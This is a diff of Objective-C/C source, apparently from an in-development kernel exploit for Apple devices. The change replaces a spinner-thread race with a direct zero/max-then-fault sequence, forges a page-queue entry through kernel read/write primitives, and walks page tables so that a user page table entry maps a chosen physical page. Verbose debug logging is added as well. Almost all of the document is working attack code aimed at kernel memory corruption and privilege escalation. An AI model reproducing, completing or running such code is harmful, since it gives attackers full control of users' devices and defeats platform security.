@@ -7594,6 +7594,12 @@ static void Stage3Unpin32Entry(void)
                     for (int c = 63; c >= 4; --c) if (w[c*2] & 1) { slot = c; rule = 3; break; }
                 if (slot < 0) { PLog(@"ATT%d no valid ctx slot", attempt); dev=nil; q=nil; continue; }
                 uint64_t gpuRootPA = w[slot*2] & 0x3FFFFFFC000ULL;
+                PLog(@"ATT%d slot=%d rule=%d root=%#llx d0=%016llx before=%016llx",
+                     attempt, slot, rule, gpuRootPA, w[slot*2], before[slot*2]);
+                if (attempt == 0) {
+                    for (int c = 4; c < 16; ++c)
+                        PLog(@"ATT0 ctx[%d] before=%016llx now=%016llx", c, before[c*2], w[c*2]);
+                }
                 if (gpuRootPA >= guard) { PLog(@"ATT%d root=%#llx above guard slot=%d rule=%d beforeD0=%016llx nowD0=%016llx", attempt, gpuRootPA, slot, rule, before[slot*2], w[slot*2]); dev=nil; q=nil; if (++rootAbove >= 3) break; continue; }
                 rootAbove = 0;
                 // single-entry reads (8B each) instead of full 16KB table reads:
@@ -7940,122 +7946,74 @@ static void Stage3Unpin32Entry(void)
                     PLog(@"F86 pinCpu=%d okpin=%d", pinCpu, okpin);
                     uint64_t pb = pcpu;
                     PLog(@"F86 v68 pagesPtr=%#llx pagesEnd=%#llx", pagesPtr, pagesEnd);
-                    // ---- v76: race the +0x38 refill with a concurrent fault
-                    // spinner.  Main thread runs krw_kmax64(+0x38, X) (~1s);
-                    // a spinner thread continuously faults fresh L3 entries, so
-                    // the moment the atomic max store lands with slot==X the
-                    // next fault pops X.  X = the free page in the +0x30
-                    // single-slot (q0/q2/q3 == 0, qs 3/4, FTE rd=wx=0), which
-                    // we detach first with kzero64(+0x30).
+                    // ---- v82: no spinner.  kzero64(+0x38) then kmax64(+0x38,
+                    // scratch) then fault with NO reads/logs in between, so if
+                    // the slot is still 0 when the ANE store lands, max(0,
+                    // scratch) = scratch and our fault pops it.
                     {
-                        #define F86PG(pa) (pagesPtr + (((pa) >> 14) - (uint64_t)firstPnum) * 0x40ULL)
-                        #define F86PA_OF(vg) (((((vg) - pagesPtr) / 0x40ULL) + (uint64_t)firstPnum) << 14)
                         #define F86FTE(pa) (0xfffffdf000000000ULL + ((((pa) >> 14) - 0x4001293ULL) * 16ULL))
                         const uint64_t tableMask = 0x0000ffffffffc000ULL;
-                        uint64_t X = 0, XPA = 0;
-                        // v77: pick the HIGHEST-address clean free page in the
-                        // top of the vm_page array (q0/q2/q3==0, qs 3/4,
-                        // FTE rd=wx=0) so kmax64 beats any refill value.
-                        {
-                            // v77b: use the highest-PA page we mapped ourselves
-                            // (32MB mmap, page table walk -> PA), whose vm_page
-                            // is near pagesEnd and whose q_state is 9/11 with
-                            // q0/q2/q3 links (inactive queue) -- NOT clean, so
-                            // instead scan the array top for a free page.
-                            // Fall back: scan a 4MB window from the top using
-                            // 1MB reads via RawRead of 64B pages, skipping
-                            // unreadable holes.
-                            uint64_t top = pagesEnd;
-                            int scanned = 0;
-                            for (int i = 0; i < 512 && !X; ++i) {
-                                uint64_t vg = top - (uint64_t)(i + 1) * 0x40ULL;
-                                if (vg < pagesPtr) break;
-                                uint64_t q[8]; memset(q, 0, sizeof q);
-                                if (!RawRead(vg, q, 64)) continue;
-                                ++scanned;
-                                unsigned qs = (unsigned)((q[5] >> 16) & 0xf);
-                                if (!((qs == 3 || qs == 4) && q[0] == 0 && q[2] == 0 && q[3] == 0)) continue;
-                                uint64_t pa = F86PA_OF(vg);
-                                uint64_t fw[2] = {0, 0}; RawRead(F86FTE(pa), fw, 16);
-                                uint32_t rd = (uint32_t)(fw[1] & 0xffffffff), wx = (uint32_t)(fw[1] >> 32);
-                                if (rd == 0 && wx == 0) { X = vg; XPA = pa; }
+                        uint64_t XPA = 0;
+                        void *mp = mmap(NULL, 16384, PROT_READ|PROT_WRITE, MAP_PRIVATE|MAP_ANON, -1, 0);
+                        if (mp != MAP_FAILED) {
+                            *(volatile uint64_t *)mp = 0x4658364D41524B21ULL;
+                            uint64_t tva = rootVA, pa = 0; int ok = 1;
+                            for (int lvl = 0; lvl < 3; ++lvl) {
+                                uint64_t idx = (((uint64_t)mp) >> (lvl==0?36:(lvl==1?25:14))) & 0x7ffULL;
+                                uint64_t e = 0;
+                                if (!RawRead(tva + idx*8, &e, 8) || (e&3)!=3) { ok = 0; break; }
+                                if (lvl < 2) tva = (e & tableMask) + delta;
+                                else pa = e & tableMask;
                             }
-                            PLog(@"F86 v77 scanned=%d top=%#llx", scanned, top);
+                            munmap(mp, 16384);
+                            if (ok && pa) {
+                                uint64_t fw[2] = {0,0}; RawRead(F86FTE(pa), fw, 16);
+                                if ((uint32_t)fw[1] == 0 && (uint32_t)(fw[1] >> 32) == 0) XPA = pa;
+                            }
                         }
-                        PLog(@"F86 v76 X=%#llx XPA=%#llx", X, XPA);
-                        if (X) {
-                            // detach X from whatever single slot holds it
-                            for (int i = 0; i < 5; ++i) {
-                                uint64_t h = 0; RawRead(pb + hoff[i], &h, 8);
-                                if (h == X) {
-                                    int z = krw_kzero64(pb + hoff[i]);
-                                    uint64_t h2 = 0; RawRead(pb + hoff[i], &h2, 8);
-                                    PLog(@"F86 v76 detach off=%#llx z=%d h2=%#llx", hoff[i], z, h2);
-                                }
-                            }
-                            // find a run of fresh empty L3 entries
-                            static uint64_t tbl[512];
-                            int e0 = -1;
-                            if (RawRead(vpa[0] + delta, tbl, sizeof tbl)) {
-                                for (int i = 8; i < 400; ++i) {
-                                    if (tbl[i] == 0 && tbl[i+1] == 0 && tbl[i+2] == 0 && tbl[i+3] == 0) { e0 = i; break; }
-                                }
-                            }
-                            PLog(@"F86 v76 e0=%d", e0);
+                        uint64_t scratch = pb + 0x3000;
+                        PLog(@"F86 v82 scratch=%#llx XPA=%#llx", scratch, XPA);
+                        if (XPA) {
+                            uint64_t sq[8]; memset(sq, 0, sizeof sq); RawRead(scratch, sq, 64);
+                            for (int i = 0; i < 8; ++i) if (sq[i]) krw_kzero64(scratch + (uint64_t)i * 8);
+                            int r1 = krw_kmax64(scratch + 0x28, 0x0000000100800000ULL);
+                            int r2 = krw_kmax64(scratch + 0x38, ((XPA >> 14) << 32));
+                            PLog(@"F86 v82 forge r1=%d r2=%d", r1, r2);
                             int hits = 0;
-                            for (int round = 0; round < 4 && !hits && e0 > 0; ++round) {
-                                // use fresh empty entries each round
+                            for (int round = 0; round < 6 && !hits; ++round) {
                                 static uint64_t t3[512];
                                 int fe = -1;
                                 if (RawRead(vpa[0] + delta, t3, sizeof t3))
-                                    for (int i = 8; i < 500; ++i) if (t3[i] == 0) { fe = i; break; }
+                                    for (int i = 500; i < 2040; ++i) if (t3[i] == 0) { fe = i; break; }
                                 if (fe < 0) break;
-                                g_f86sp_base = base;
-                                g_f86sp_next = 8;
-                                g_f86sp_end = 480;
-                                g_f86sp_run = 1;
-                                pthread_t sp; pthread_create(&sp, NULL, F86SpinWorker, NULL);
-                                // kmax the slot to X; spinner faults continuously
-                                int sok = krw_kmax64(pb + 0x38, X);
+                                int z = krw_kzero64(pb + 0x38);
+                                int sok = krw_kmax64(pb + 0x38, scratch);
+                                // immediate fault, no reads/logs before this
+                                volatile uint64_t *fv = (volatile uint64_t *)(base + (uint64_t)fe * 16384ULL);
+                                volatile int faulted = 0;
+                                if (sigsetjmp(g_f86jb, 1) == 0) {
+                                    g_f86jb_ok = 1; fv[0] = 0x7777; g_f86jb_ok = 0; faulted = 1;
+                                } else { g_f86jb_ok = 0; faulted = -1; }
                                 uint64_t s1 = 0; RawRead(pb + 0x38, &s1, 8);
-                                int done = g_f86sp_next;
-                                g_f86sp_run = 0;
-                                pthread_join(sp, NULL);
-                                PLog(@"F86 v76 round=%d sok=%d faults=%d s1=%#llx", round, sok, done, s1);
-                                // after spinner stops, if slot holds X, fault immediately
-                                if (s1 == X) {
-                                    volatile uint64_t *fv = (volatile uint64_t *)(base + (uint64_t)fe * 16384ULL);
-                                    volatile int faulted = 0;
-                                    if (sigsetjmp(g_f86jb, 1) == 0) {
-                                        g_f86jb_ok = 1; fv[0] = 0x7777; g_f86jb_ok = 0; faulted = 1;
-                                    } else { g_f86jb_ok = 0; faulted = -1; }
-                                    uint64_t pte = 0; RawRead(vpa[0] + delta + (uint64_t)fe * 8, &pte, 8);
-                                    PLog(@"F86 v76 post-fault fe=%d fault=%d pte=%016llx got=%#llx wantPA=%#llx HIT=%d",
-                                         fe, (int)faulted, pte, pte & tableMask, XPA, (pte & tableMask) == XPA);
-                                    if ((pte & tableMask) == XPA) { hits = 1; break; }
-                                }
-                                // scan L3 for any entry pointing at XPA (spinner faults during kmax)
+                                uint64_t pte = 0; RawRead(vpa[0] + delta + (uint64_t)fe * 8, &pte, 8);
+                                uint64_t got = pte & tableMask;
+                                PLog(@"F86 v82 round=%d z=%d sok=%d fault=%d s1=%#llx pte=%016llx got=%#llx HIT=%d",
+                                     round, z, sok, (int)faulted, s1, pte, got, got == XPA);
+                                if (got == XPA) { hits = 1; break; }
                                 static uint64_t tbl2[512];
                                 if (RawRead(vpa[0] + delta, tbl2, sizeof tbl2)) {
-                                    for (int i = 1; i < 512; ++i) {
-                                        uint64_t e = tbl2[i];
-                                        if ((e & 3) == 3 && (e & tableMask) == XPA) {
-                                            volatile uint64_t *fv = (volatile uint64_t *)(base + (uint64_t)i * 16384ULL);
-                                            uint64_t v0 = 0;
-                                            if (sigsetjmp(g_f86jb, 1) == 0) { g_f86jb_ok = 1; v0 = fv[0]; g_f86jb_ok = 0; }
-                                            else { g_f86jb_ok = 0; }
-                                            PLog(@"F86 v76 HIT eidx=%d pte=%016llx v0=%016llx", i, e, v0);
-                                            hits = 1;
+                                    for (int i = 8; i < 512; ++i) {
+                                        if ((tbl2[i] & 3) == 3 && (tbl2[i] & tableMask) == XPA) {
+                                            PLog(@"F86 v82 HIT eidx=%d pte=%016llx", i, tbl2[i]);
+                                            hits = 1; break;
                                         }
                                     }
                                 }
                                 if (hits) break;
-                                // reset slot to 0 and retry: need to clear refilled value first
-                                krw_kzero64(pb + 0x38);
                             }
-                            PLog(@"F86 v76 done hits=%d", hits);
+                            PLog(@"F86 v82 done hits=%d", hits);
                             krw_transport_quiesce(5000);
-                            PLog(@"F86 v76 quiesce done");
+                            PLog(@"F86 v82 quiesce done");
                         }
                     }
                     PLog(@"F86 done");
